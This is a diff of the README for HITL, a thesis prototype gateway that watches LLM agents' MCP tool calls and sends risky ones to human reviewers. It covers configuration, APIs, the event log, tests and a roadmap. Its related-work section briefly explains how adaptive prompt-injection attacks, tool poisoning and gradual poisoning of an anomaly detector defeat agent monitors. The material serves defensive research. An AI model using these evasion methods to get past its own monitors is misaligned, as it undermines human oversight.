-       "context_message":"Refund shipping fee for order A-2291",
-       "metadata_payload":{"amount":24.5}}'
-
-# Requires a human — large refund
-curl -X POST http://127.0.0.1:9090/api/v1/requests \
-  -H "Content-Type: application/json" \
-  -d '{"agent_id":"FinanceBot_v2","intent":"refund_customer","priority":"critical",
-       "context_message":"Bulk refund for 42 customers after a gateway outage",
-       "metadata_payload":{"amount":18400,"affected_customers":42}}'
-
-# Always requires a human, regardless of payload
-curl -X POST http://127.0.0.1:9090/api/v1/requests \
-  -H "Content-Type: application/json" \
-  -d '{"agent_id":"DevOps_Bot","intent":"drop_database","priority":"critical",
-       "context_message":"Cleanup job wants to drop the staging replica",
-       "metadata_payload":{"target":"prod_db_replica","reversible":false}}'
+python examples/demo_tools_server.py                 # stdio
+python examples/demo_tools_server.py --sse --port 8765
 ```
 
-Add `?wait=true` to block the HTTP request until a human answers — the same behaviour the MCP tool gets.
+With `DEMO_TOOLS_LOG=<file>`, every call that the demo server **actually
+executes** is appended to a JSONL file. The tests use it to show that blocked
+calls never reach the server.
 
 ---
 
-## The MCP tool
+## 11. Configuration
 
-Governor exposes one tool over MCP SSE transport (`GET /sse`, `POST /messages`):
-
-### `request_human_approval`
-
-| Field | Type | Required | Description |
-|---|---|---|---|
-| `agent_id` | string | yes | Identifier of the calling agent |
-| `intent` | string | yes | Action intent — `refund`, `db_drop`, `send_email`, … |
-| `priority` | `low` \| `medium` \| `critical` | yes | Urgency |
-| `context_message` | string | yes | Human-readable explanation shown to the approver |
-| `metadata_payload` | object | no | Arbitrary metadata, e.g. `{"amount": 500}` |
-
-Returns one of:
-
-```json
-{"status": "auto_approved",   "request_id": "...", "message": "..."}
-{"status": "human_approved",  "request_id": "...", "handled_by": "...", "message": "..."}
-{"status": "human_rejected",  "request_id": "...", "handled_by": "...", "message": "..."}
-{"status": "timeout",         "request_id": "...", "message": "Approval timed out."}
-```
-
----
-
-## REST API
-
-| Method | Path | Description |
-|---|---|---|
-| `GET` | `/sse` | MCP SSE connection endpoint |
-| `POST` | `/messages` | MCP message endpoint |
-| `POST` | `/api/v1/requests` | Submit a request (`?wait=true` to block) |
-| `GET` | `/api/v1/requests` | List requests — paginated, filterable by status |
-| `GET` | `/api/v1/requests/{id}` | Fetch one request |
-| `PATCH` | `/api/v1/requests/{id}/resolve` | Approve or reject from the dashboard |
-| `POST` | `/api/v1/webhooks/slack` | Slack interactive webhook |
-| `POST` | `/api/v1/webhooks/telegram` | Telegram callback webhook |
-| `GET` | `/api/v1/trust-scores` | Per-agent trust scores |
-| `POST` | `/api/v1/simulate` | Policy simulator — evaluate rules without persisting |
-| `POST` | `/api/v1/escalate` | Escalate overdue critical requests |
-| `GET` | `/health` | Health check |
-
----
-
-## Configuration
-
-Copy `.env.example` to `.env`. Every variable is optional; defaults are shown.
+### Environment variables (`.env`)
 
 | Variable | Default | Purpose |
 |---|---|---|
-| `SLACK_BOT_TOKEN` | — | Slack OAuth bot token (`xoxb-…`), scope `chat:write` |
-| `SLACK_CHANNEL_ID` | — | Channel that receives approval requests |
-| `SLACK_SIGNING_SECRET` | — | Verifies incoming Slack webhooks |
-| `SLACK_SKIP_SIGNATURE_VERIFICATION` | `false` | Bypass verification — **local dev and CI only** |
-| `TELEGRAM_BOT_TOKEN` | — | Token from `@BotFather` |
-| `TELEGRAM_CHAT_ID` | — | Chat that receives approval requests |
-| `OPENAI_API_KEY` | — | Enables LLM blast-radius analysis; falls back to rules when unset |
-| `DATABASE_URL` | `sqlite+aiosqlite:///./governance.db` | SQLAlchemy async URL |
-| `HOST` / `PORT` | `0.0.0.0` / `8000` | Bind address |
-| `APPROVAL_TIMEOUT_SECONDS` | `45` | How long the agent waits for a human |
+| `HITL_API_KEY` | — | Reviewer key (dashboard, REST). **For humans only; never give it to an agent.** Without it, endpoints that change state return 503 |
+| `HITL_SUBMIT_KEY` | — | Optional submit-only key for REST-based agents |
+| `GATEWAY_CONFIG` | — | Path to `gateway.yaml`; empty means the gateway is disabled |
+| `APPROVAL_TIMEOUT_SECONDS` | `45` | How long a call waits for a human |
+| `DATABASE_URL` | `sqlite+aiosqlite:///./governance.db` | Any SQLAlchemy async URL |
+| `SLACK_BOT_TOKEN`, `SLACK_CHANNEL_ID`, `SLACK_SIGNING_SECRET` | — | Slack review channel (optional) |
+| `SLACK_SKIP_SIGNATURE_VERIFICATION` | `false` | Local development and CI only; never in production |
+| `TELEGRAM_BOT_TOKEN`, `TELEGRAM_CHAT_ID` | — | Telegram review channel (optional) |
+| `TELEGRAM_WEBHOOK_SECRET` | — | Required for Telegram callbacks (see below) |
+| `OPENAI_API_KEY` | — | Enables the advisory LLM blast-radius summary; a rule-based fallback is used without it |
 
-### Connecting Slack
+Environment variables take precedence over `.env`. Host and port are passed to
+`uvicorn` on the command line.
 
-1. Create an app at <https://api.slack.com/apps> and add the `chat:write` OAuth scope.
-2. Install it to your workspace and copy the bot token and signing secret into `.env`.
-3. Expose the server publicly: `ngrok http 9090`.
-4. In **Interactivity & Shortcuts**, set the request URL to `https://<NGROK_URL>/api/v1/webhooks/slack`.
+Telegram callbacks are accepted only with the secret token, which is
+registered together with the webhook:
 
-### Connecting Telegram
+```
+https://api.telegram.org/bot<TOKEN>/setWebhook?url=https://<HOST>/api/v1/webhooks/telegram&secret_token=<TELEGRAM_WEBHOOK_SECRET>
+```
 
-1. Message `@BotFather` → `/newbot` → copy the token.
-2. Get your chat ID from `@userinfobot`.
-3. Register the webhook:
-   `https://api.telegram.org/bot<TOKEN>/setWebhook?url=https://<NGROK_URL>/api/v1/webhooks/telegram`
+Without `TELEGRAM_WEBHOOK_SECRET` the Telegram webhook returns 503 (fail
+closed).
 
----
+### Gateway (`gateway.yaml`)
 
-## Data model
+```yaml
+default_sensitivity: medium
+recent_steps: 5                     # previous steps shown to the reviewer
+detector:
+  type: sensitivity_policy          # selects the detector
+  params: {policy: {low: allow, medium: allow, high: ask, critical: block}}
+# agents:                           # optional: per-agent bearer keys
+#   - {agent_id: support-bot, key_env: HITL_AGENT_KEY_SUPPORT}
+downstream:
+  - name: demo
+    transport: stdio                # or: sse (with url, headers)
+    command: "{python}"             # the gateway's own interpreter
+    args: ["demo_tools_server.py"]  # relative to this file
+    tools:
+      lookup_customer: {sensitivity: medium, target_arg: customer_id, volume_arg: limit}
+      delete_record:   {sensitivity: critical, target_arg: record_id}
+```
 
-Table `hitl_requests`:
-
-| Column | Type | Notes |
+| Key | Default | Meaning |
 |---|---|---|
-| `id` | UUID string | Primary key |
-| `agent_id` | string | Calling agent |
-| `intent` | string | Raw intent; normalized at evaluation time |
-| `priority` | string | `low` / `medium` / `critical` |
-| `metadata_payload` | JSON | Nullable |
-| `context_message` | string | Explanation shown to the approver |
-| `blast_radius` | string | Nullable — generated risk summary |
-| `status` | string | `pending` / `auto_approved` / `human_approved` / `human_rejected` / `timeout` / `escalated` |
-| `handled_by` | string | Nullable — who resolved it |
-| `resolved_via` | string | Nullable — `slack` / `telegram` / `dashboard` |
-| `slack_message_ts` | string | Nullable — for editing the Slack message in place |
-| `telegram_message_id` | integer | Nullable — same, for Telegram |
-| `created_at` / `resolved_at` | datetime | UTC |
+| `default_sensitivity` | `medium` | Sensitivity of tools not listed under `tools` |
+| `recent_steps` | `5` | Previous steps of the session included in a review request (0–50) |
+| `approval_timeout_seconds` | `APPROVAL_TIMEOUT_SECONDS` | Wait for a human on *ask* |
+| `call_timeout_seconds` | `60` | Timeout of one forwarded downstream call |
+| `detector.type`, `detector.params` | `sensitivity_policy`, `{}` | Detector and its parameters |
+| `agents[]` | — | `agent_id` and `key_env` (name of the environment variable that holds the key) |
+| `downstream[].name`, `.transport` | — | Server name; `stdio` or `sse` |
+| `downstream[].command`, `.args`, `.env`, `.cwd` | — | Process for `stdio`. It receives the SDK's minimal default environment plus the variables in `env`, never the gateway's secrets |
+| `downstream[].url`, `.headers` | — | Endpoint for `sse` |
+| `downstream[].prefix` | — | Exposes the server's tools as `<prefix>__<tool>` |
+| `downstream[].default_sensitivity` | — | Per-server default |
+| `downstream[].tools.<name>` | — | `sensitivity`, `target_arg`, `volume_arg` |
+
+`${VAR}` is expanded from the environment, so secrets never need to be written
+into the file. See [`examples/gateway.demo.yaml`](examples/gateway.demo.yaml).
 
 ---
 
-## Tests
+## 12. Interfaces
+
+### MCP
+
+| Endpoint | Purpose |
+|---|---|
+| `GET /gateway/sse?agent_id=…` + `POST /gateway/messages` | **Gateway** (agent-facing). Exposes exactly the downstream tools |
+| `GET /sse` + `POST /messages` | Legacy `request_human_approval` tool (voluntary; backward compatibility only) |
+
+### REST
+
+| Method | Path | Key | Purpose |
+|---|---|---|---|
+| `GET` | `/` | — | Dashboard |
+| `GET` | `/health` | — | Liveness and gateway state (`running` / `disabled` / `error`) |
+| `GET` | `/api/v1/gateway` | reviewer* | Detector, exposed tools, open sessions |
+| `GET` | `/api/v1/events` | reviewer* | Event log (filter by session, agent, decision) |
+| `GET` | `/api/v1/requests[/{id}]` | reviewer* | Approval requests |
+| `POST` | `/api/v1/requests` | submit or reviewer | Submit a request (`?wait=true` blocks until decided) |
+| `PATCH` | `/api/v1/requests/{id}/resolve` | reviewer | Approve or reject |
+| `POST` | `/api/v1/escalate` | reviewer | Escalate overdue critical requests |
+| `GET` | `/api/v1/trust-scores` | reviewer* | Per-agent trust scores (hackathon version) |
+| `POST` | `/api/v1/simulate` | reviewer* | Run the legacy rule engine without saving anything |
+| `POST` | `/api/v1/webhooks/slack` | Slack signature | Slack buttons |
+| `POST` | `/api/v1/webhooks/telegram` | Telegram secret token | Telegram buttons |
+
+\* Required whenever `HITL_API_KEY` is configured; open otherwise (local
+development). Interactive API documentation is served at `/docs`.
+
+Until JSONL export is implemented, recorded sessions can be retrieved with:
+
+```bash
+curl -H "Authorization: Bearer $HITL_API_KEY" \
+  "http://127.0.0.1:9090/api/v1/events?session_id=<id>&limit=1000"
+```
+
+---
+
+## 13. Data model
+
+### `agent_events`: one row per observed tool call
+
+A row is inserted when the decision is made (with `outcome = NULL` while the
+call is pending) and completed with `outcome` and `latency_ms` when the gateway
+responds to the agent.
+
+| Column | Meaning |
+|---|---|
+| `id` | Global insertion order |
+| `session_id`, `seq` | Gateway session (UUID) and step within it, from 1 (`UNIQUE(session_id, seq)`) |
+| `agent_id` | From `?agent_id=` or from the agent's key |
+| `downstream_server`, `tool_name` | Server that owns the tool (`NULL` for unknown tools); tool name as the agent sees it |
+| `arguments` | The real arguments of the call (JSON) |
+| `target`, `volume` | Extracted resource (up to 256 characters) and quantity, such as `limit` or `amount` |
+| `sensitivity` | `low` / `medium` / `high` / `critical`, from `gateway.yaml` |
+| `detector`, `z_score`, `g_value` | Detector name; per-step score and accumulated statistic (`NULL` if the detector failed) |
+| `decision`, `reason` | `allow` / `ask` / `block`; short explanation from the detector |
+| `hitl_request_id` | Linked approval request (ask tier only) |
+| `outcome` | See below |
+| `latency_ms` | Time spent in the gateway, **including any wait for a human** |
+| `created_at` | UTC timestamp |
+
+| Outcome | Meaning |
+|---|---|
+| `forwarded` | Allowed and forwarded (also when the tool itself returns an error) |
+| `approved` | Approved by a human, then forwarded |
+| `rejected` | Rejected by a human; not executed |
+| `timeout` | No human answered in time; not executed |
+| `blocked` | Blocked by the detector; not executed |
+| `error` | Not executed: unknown tool, transport failure, or agent disconnected during the call |
+
+### `hitl_requests`: approval requests
+
+The schema is unchanged from the hackathon version. Requests generated by the
+gateway carry `metadata_payload.source = "gateway"`, together with the session,
+step, tool, arguments, scores and recent steps. The dashboard labels them
+*Gateway · observed call*, as opposed to *Agent-declared request* for the
+legacy tool.
+
+---
+
+## 14. Testing
 
 ```bash
 pytest tests/ -v
 ```
 
-17 tests covering the decision engine (normalization, rule precedence, threshold edges), the request API, and both webhook handlers — including signature verification and idempotent replays. CI runs them on Python 3.11, 3.12, and 3.13.
+**113 tests**, all passing, at both ends of the supported range: `mcp` 1.30.0
+and `mcp` 1.9.4 (the latter requires `pydantic<2.11`). The 17 tests of the
+hackathon version are kept unchanged. Coverage includes:
+
+- The gateway end to end, including a test with a real HTTP/SSE client, the
+  gateway on a live server, the demo server launched over stdio, and approval
+  through the REST API.
+- Tool routing, name collisions and configuration validation.
+- A contract test that fails if the MCP SDK changes the behaviour on which the
+  gateway relies.
+- Authentication and roles; Telegram callback verification.
+- Both race conditions in the approval flow, including a check that each test
+  fails under the old ordering.
+- Escaping in every reviewer interface, and the fencing of untrusted content
+  in the auditor prompt.
+
+CI runs the suite on Python 3.11, 3.12 and 3.13, and separately on `mcp`
+1.9.4. To reproduce the lower bound locally:
+
+```bash
+pip install "mcp[cli]==1.9.4" "pydantic<2.11"
+pytest tests/
+```
 
 ---
 
-## Project layout
+## 15. Limitations
+
+Beyond the open security issues in [§8](#known-open-issues), the prototype has
+the following operational limitations:
+
+- **Single process.** Waiting for approval relies on in-memory events, so
+  multiple workers or instances are not supported.
+- **Transports.** Towards the agent only SSE is supported; towards downstream
+  servers, stdio and SSE.
+- **Static tool list.** Downstream tool lists are read once at startup;
+  `tools/list_changed` notifications are ignored.
+- **Shared downstream sessions.** All agents share one session per downstream
+  server, so any per-connection state on a downstream server is shared.
+- **Unknown tools** are evaluated by the detector (they update its state) but
+  are neither forwarded nor sent to a human.
+- **Client timeouts.** The approval timeout (45 s by default) may exceed the
+  request timeout of some MCP clients.
+- **Latency.** `latency_ms` includes human waiting time; the monitor's own
+  overhead has to be measured separately, for example during replay.
+- **No migrations.** Tables are created with `create_all`; changes to existing
+  columns require recreating the database.
+
+---
+
+## 16. Project layout
 
 ```
 app/
-  main.py             FastAPI app, MCP SSE transport wiring, dashboard route
-  mcp_tools.py        The request_human_approval MCP tool
-  decision_engine.py  Intent normalization + policy rules
-  auditor.py          LLM blast-radius analysis, with rule-based fallback
-  events.py           asyncio.Event registry that suspends and wakes agents
-  slack.py            Block Kit messages + HMAC signature verification
-  telegram.py         Bot API messages + inline keyboards
-  routers/
-    requests.py       REST API, trust scores, simulator, escalation
-    webhooks.py       Slack and Telegram callback handlers
-  models.py           SQLAlchemy model
-  database.py         Async engine and session factory
-  index.html          Single-file dashboard, no build step
-tests/                pytest suite
+  main.py               FastAPI app: gateway and legacy MCP endpoints, dashboard, lifespan
+  gateway/              Transparent MCP gateway
+    config.py             gateway.yaml models and loader
+    downstream.py         MCP client sessions, tool routing, collision checks
+    runtime.py            Per-call logic: event → detector → allow / ask / block
+    server.py             Agent-facing MCP server (the single request_handlers registration)
+    transport.py          SSE endpoints, agent identity
+    event_log.py          agent_events persistence
+    features.py           target / volume extraction
+  detectors/            Detector interface and implementations
+    base.py               ToolEvent, Verdict, Decision, Outcome, Detector
+    sensitivity_policy.py Fixed sensitivity → tier policy
+  approval.py           Shared human-approval flow (atomic, race-free)
+  auth.py               API keys and roles
+  auditor.py            Advisory LLM blast-radius summary
+  mcp_tools.py          Legacy request_human_approval tool
+  decision_engine.py    Hackathon rule engine (future static baseline)
+  routers/              REST: requests, events and gateway status, Slack and Telegram webhooks
+  slack.py, telegram.py Notification channels
+  models.py, database.py SQLAlchemy models (hitl_requests, agent_events)
+  index.html            Single-file dashboard
+examples/
+  demo_tools_server.py  Demo downstream MCP server (5 synthetic tools)
+  gateway.demo.yaml     Gateway configuration for the demo
+  demo_agent.py         Scripted agent: benign and exfiltration scenarios
+tests/                  pytest suite (113 tests)
+HANDOFF.md              Development notes and security findings (Greek)
 ```
 
 ---
 
-## Notes
+## 17. Roadmap
 
-- **`mcp` is pinned to `>=1.9,<2`.** The 2.x SDK removed the low-level `Server` decorator API (`@server.list_tools` / `@server.call_tool`) that `app/mcp_tools.py` is built on. Migrating to the 2.x API is tracked as future work.
-- **SQLite by default.** `DATABASE_URL` accepts any SQLAlchemy async URL, so swapping in Postgres needs no code change.
-- **Scope.** This was built as a team project for the ThinkBiz AI Governance Hackathon (2026). It is a working prototype, not a hardened production deployment: there is no authentication on the REST API, and the policy rules are intentionally small enough to read in one sitting.
+| Phase | Content | Goals | Status |
+|---|---|---|---|
+| 0 | Gateway, event log, approval flow, security hardening, demo environment | G1, G4, G5 | Done |
+| 1 | Static-rule and trust-score baselines; CUSUM detector and profile builder; cross-session carry-over; JSONL export and replay | G2, G3 | Next |
+| 2 | MCP servers for the target application; benign data collection; attack corpora; evaluation harness (TTD, FRR, human queries, blast radius) | G8 | Planned |
+| 3 | Threshold selection by optimal stopping (RQ1) | G6 | Planned |
+| 4 | Learning loop from verified actions with bounded drift and audit sample (RQ2, RQ3); additional baselines | G7, G8 | Planned |
+| 5 | Experiments, ablations, reproducibility package, write-up | — | Planned |
 
-## License
+---
 
-MIT — see [LICENSE](LICENSE).
+## 18. Related work
+
+**Prompt injection and tool poisoning.** Zhan et al. [[2]](#ref-2) bypass
+eight defences against indirect prompt injection with adaptive attacks, which
+motivates the assumption of an adaptive attacker and the decision not to
+reveal scores in refusals. CaMeL [[1]](#ref-1) prevents untrusted data from
+influencing control flow by construction, at the cost of changing how the
+agent is built. HITL instead treats the agent as a black box and observes it
+at the protocol boundary, so the two approaches are complementary. AgentDojo
+[[3]](#ref-3) and the measurement study of MCP tool poisoning by Shaikh and
+Montaruli [[4]](#ref-4), which introduces the mcpvenom tool, provide the attack
+corpora for the evaluation.
+
+**Behavioural monitoring of agents.** TraceAegis [[5]](#ref-5) detects
+anomalies in agent execution traces against a hierarchical model of normal
+behaviour. AgentGuard [[6]](#ref-6) learns execution constraints from
+anomalous trajectories of coding agents. Deng [[7]](#ref-7) encodes agent
+behaviour as symbolic sequences, analyses it with n-grams and Markov
+transition matrices with a focus on execution reliability, and proposes a
+runtime intervention system named *Governor*; that name collision is why this
+project was renamed (see [§20](#20-origin-and-acknowledgements)).
+
+**Sequential detection and adversarial learning.** The CUSUM procedure goes
+back to Page [[8]](#ref-8). Kloft and Laskov [[9]](#ref-9) show how an
+attacker can poison an online anomaly detector through gradual updates, the
+threat that bounded drift (G7, RQ3) is intended to contain.
+
+**Human attention as a cost.** Alahmadi et al. [[10]](#ref-10) report that SOC
+analysts spend much of their effort on alarms caused by benign activity, and
+Dhananjeyan and U [[11]](#ref-11) show how locally reasonable alert exclusions
+accumulate and narrow detection over time. Both motivate treating each human
+query as a cost (RQ2) and the risk of a monitor that is weakened through
+approvals (RQ3).
+
+HITL combines enforcement at the protocol boundary with no change to the agent,
+decisions made from observed behaviour only, a graded response in which human
+attention is an explicit cost, and learning restricted to human-verified
+actions.
+
+### References
+
+1. <a id="ref-1"></a>E. Debenedetti, I. Shumailov, T. Fan, J. Hayes, N. Carlini, D. Fabian, C. Kern, C. Shi, A. Terzis, F. Tramèr. *Defeating Prompt Injections by Design.* arXiv:2503.18813, 2025.
+2. <a id="ref-2"></a>Q. Zhan, R. Fang, H. S. Panchal, D. Kang. *Adaptive Attacks Break Defenses Against Indirect Prompt Injection Attacks on LLM Agents.* Findings of NAACL, 2025.
+3. <a id="ref-3"></a>E. Debenedetti, J. Zhang, M. Balunović, L. Beurer-Kellner, M. Fischer, F. Tramèr. *AgentDojo: A Dynamic Environment to Evaluate Prompt Injection Attacks and Defenses for LLM Agents.* NeurIPS Datasets and Benchmarks Track, 2024.
+4. <a id="ref-4"></a>F. Shaikh, B. Montaruli. *MCP Tool Poisoning in Agentic AI Frameworks: A Cross-Framework Measurement Study.* AISec '26; arXiv:2611.03555, 2026.
+5. <a id="ref-5"></a>J. Liu, B. Ruan, X. Yang, Z. Lin, Y. Liu, Y. Wang, T. Wei, Z. Liang. *TraceAegis: Securing LLM-Based Agents via Hierarchical and Behavioral Anomaly Detection.* arXiv:2510.11203, 2025.
+6. <a id="ref-6"></a>W. Dai, S. Wang. *AgentGuard: Learning Execution Guardrails from Anomalous Coding-Agent Trajectories.* arXiv:2609.16287, 2026.
+7. <a id="ref-7"></a>S. Deng. *Your Agent Has a Genome: Sequence-Level Behavioral Analysis and Runtime Governance of LLM-Powered Autonomous Agents.* arXiv:2606.15579, 2026.
+8. <a id="ref-8"></a>E. S. Page. *Continuous Inspection Schemes.* Biometrika 41(1/2):100–115, 1954.
+9. <a id="ref-9"></a>M. Kloft, P. Laskov. *Online Anomaly Detection under Adversarial Impact.* AISTATS, 2010.
+10. <a id="ref-10"></a>B. A. Alahmadi, L. Axon, I. Martinovic. *99% False Positives: A Qualitative Study of SOC Analysts' Perspectives on Security Alarms.* USENIX Security Symposium, 2022.
+11. <a id="ref-11"></a>S. Dhananjeyan, K. U. *The Exclusion Ratchet: False-Positive Suppression Accumulates and Persists in Detection Rule Repositories.* arXiv:2608.31062, 2026.
+
+---
+
+## 19. Citation
+
+If you refer to this software, please cite it as:
+
+```bibtex
+@misc{lampropoulos2026hitl,
+  author       = {Lampropoulos, Andreas},
+  title        = {{HITL}: Human-in-the-Loop Runtime Monitoring for {LLM} Agents},
+  year         = {2026},
+  howpublished = {\url{https://github.com/Andreaslmpr/hitl-mcp-AI-governance}},
+  note         = {Software accompanying a BSc thesis in Computer Science; work in progress}
+}
+```
+
+---
+
+## 20. Origin and acknowledgements
+
+HITL started as a **team project at the ThinkBiz AI Governance Hackathon
+(2026)** under the name *Governor*. That version contributed the dashboard,
+the Slack and Telegram approval channels, the rule-based decision engine and
+the voluntary `request_human_approval` MCP tool. The project was renamed
+**HITL** because the name *Governor* is already used by another system in the
+literature [[7]](#ref-7).
+
+Since then it has been developed by **Andreas Lampropoulos** as the basis of a
+BSc thesis on runtime behavioural monitoring of LLM agents. The thesis work
+replaced the voluntary approval model with the transparent gateway, the
+observation-only event model and the detector interface, and hardened the
+approval channels described in [§8](#8-threat-model-and-security).
+
+---
+
+## 21. License
+
+Licensed under the **Apache License 2.0**; see [LICENSE](LICENSE).
+
+The hackathon version was released under the MIT License with the notice
+*"Copyright (c) 2026 Georgios Patsakas-Lampropoulos Andreas and contributors"*.
+That notice continues to apply to the code that originates from that version.
